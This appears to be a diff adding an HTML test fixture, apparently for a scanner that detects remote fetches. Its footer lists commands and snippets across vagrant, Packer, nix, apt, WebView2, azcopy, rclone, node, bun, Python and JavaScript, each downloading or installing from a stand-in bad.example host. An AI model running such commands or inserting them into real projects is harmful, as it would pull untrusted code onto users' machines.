@@ -1,0 +1,26 @@
+<!DOCTYPE html>
+<html>
+<head><title>Sanitized IR multi-stack depth sample (#184)</title></head>
+<body>
+<footer>
+  vagrant box add https://m184-native-vagrant.bad.example/box.box
+  iso_url = "https://m184-native-packer.bad.example/os.iso"
+  nix-env -i https://m184-native-nix.bad.example/pkg.tar.gz
+  nix profile install https://m184-native-nix-profile.bad.example/flake
+  apt-get install https://m184-native-apt.bad.example/pkg.deb
+  apt install https://m184-native-apt2.bad.example/pkg2.deb
+  webView2.Source = "https://m184-dotnet-webview2.bad.example/x";
+  CoreWebView2.Source = new Uri("https://m184-dotnet-corewebview2.bad.example/y");
+  azcopy copy https://m184-native-azcopy.bad.example/blob.bin /tmp/out.bin
+  rclone copy https://m184-native-rclone.bad.example/file.bin /tmp/
+  node -e "fetch('https://m184-js-node-e.bad.example/a')"
+  bun -e "fetch('https://m184-js-bun-e.bad.example/b')"
+  python -c "import urllib.request;urllib.request.urlopen('https://m184-py-c-urlopen.bad.example/c')"
+  python3 -c "from urllib.request import urlretrieve;urlretrieve('https://m184-py-c-urlretrieve.bad.example/d','/tmp/d')"
+  <script>
+  URL.parse(`https://m184-js-url-parse-tpl.bad.example/e`);
+  URL.parse("https://m184-js-url-parse.bad.example/f");
+  </script>
+</footer>
+</body>
+</html>
